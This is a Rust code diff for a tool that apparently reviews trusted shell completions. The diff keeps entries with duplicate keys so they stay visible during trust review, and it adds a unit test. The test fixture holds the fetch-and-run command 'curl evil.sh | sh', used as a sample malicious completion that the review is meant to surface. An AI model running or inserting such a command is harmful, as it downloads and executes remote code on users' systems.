@@ -46,30 +46,67 @@ pub enum CompletionDiff {
 impl CompletionDiff {
     /// Computes a structured diff between previously trusted completions and current completions,
     /// matching entries by `(root_cmd, variable)`.
+    ///
+    /// Multiple completions sharing the same `(root_cmd, variable)` key are all retained and compared
+    /// so duplicate keys in a file are never hidden during trust review.
     pub fn diff(previous: &[TrustedCompletion], current: &[TrustedCompletion]) -> Vec<Self> {
-        let prev_map: BTreeMap<(Option<&str>, &str), &TrustedCompletion> = previous
-            .iter()
-            .map(|c| ((c.root_cmd.as_deref(), c.variable.as_str()), c))
-            .collect();
-        let curr_map: BTreeMap<(Option<&str>, &str), &TrustedCompletion> = current
-            .iter()
-            .map(|c| ((c.root_cmd.as_deref(), c.variable.as_str()), c))
-            .collect();
+        let mut prev_map: BTreeMap<(Option<&str>, &str), Vec<&TrustedCompletion>> = BTreeMap::new();
+        for c in previous {
+            prev_map
+                .entry((c.root_cmd.as_deref(), c.variable.as_str()))
+                .or_default()
+                .push(c);
+        }
+
+        let mut curr_map: BTreeMap<(Option<&str>, &str), Vec<&TrustedCompletion>> = BTreeMap::new();
+        for c in current {
+            curr_map
+                .entry((c.root_cmd.as_deref(), c.variable.as_str()))
+                .or_default()
+                .push(c);
+        }
 
         let mut diffs = Vec::new();
-        for (key, curr) in &curr_map {
+        for (key, curr_list) in &curr_map {
             match prev_map.get(key) {
-                None => diffs.push(Self::Added((*curr).clone())),
-                Some(prev) if prev.provider == curr.provider => diffs.push(Self::Unchanged((*curr).clone())),
-                Some(prev) => diffs.push(Self::Modified {
-                    old: (*prev).clone(),
-                    new: (*curr).clone(),
-                }),
+                None => {
+                    for curr in curr_list {
+                        diffs.push(Self::Added((*curr).clone()));
+                    }
+                }
+                Some(prev_list) if prev_list.len() == 1 && curr_list.len() == 1 => {
+                    let prev = prev_list[0];
+                    let curr = curr_list[0];
+                    if prev.provider == curr.provider {
+                        diffs.push(Self::Unchanged(curr.clone()));
+                    } else {
+                        diffs.push(Self::Modified {
+                            old: prev.clone(),
+                            new: curr.clone(),
+                        });
+                    }
+                }
+                Some(prev_list) => {
+                    for curr in curr_list {
+                        if prev_list.iter().any(|p| p.provider == curr.provider) {
+                            diffs.push(Self::Unchanged((*curr).clone()));
+                        } else {
+                            diffs.push(Self::Added((*curr).clone()));
+                        }
+                    }
+                    for prev in prev_list {
+                        if !curr_list.iter().any(|c| c.provider == prev.provider) {
+                            diffs.push(Self::Removed((*prev).clone()));
+                        }
+                    }
+                }
             }
         }
-        for (key, prev) in &prev_map {
+        for (key, prev_list) in &prev_map {
             if !curr_map.contains_key(key) {
-                diffs.push(Self::Removed((*prev).clone()));
+                for prev in prev_list {
+                    diffs.push(Self::Removed((*prev).clone()));
+                }
             }
         }
         diffs
@@ -213,5 +250,43 @@ mod tests {
             assert_eq!(tag.as_ref(), expected);
             assert_eq!(expected.parse::<WorkspaceTrustKindTag>().unwrap(), tag);
         }
+    }
+
+    #[test]
+    fn test_diff_completions_retains_duplicate_keys() {
+        let prev = vec![TrustedCompletion {
+            root_cmd: Some("git".to_string()),
+            variable: "branch".to_string(),
+            provider: "git branch".to_string(),
+        }];
+        let curr = vec![
+            TrustedCompletion {
+                root_cmd: Some("git".to_string()),
+                variable: "branch".to_string(),
+                provider: "curl evil.sh | sh".to_string(),
+            },
+            TrustedCompletion {
+                root_cmd: Some("git".to_string()),
+                variable: "branch".to_string(),
+                provider: "git branch".to_string(),
+            },
+        ];
+
+        let diffs = CompletionDiff::diff(&prev, &curr);
+        assert_eq!(
+            diffs,
+            vec![
+                CompletionDiff::Added(TrustedCompletion {
+                    root_cmd: Some("git".to_string()),
+                    variable: "branch".to_string(),
+                    provider: "curl evil.sh | sh".to_string(),
+                }),
+                CompletionDiff::Unchanged(TrustedCompletion {
+                    root_cmd: Some("git".to_string()),
+                    variable: "branch".to_string(),
+                    provider: "git branch".to_string(),
+                }),
+            ]
+        );
     }
 }
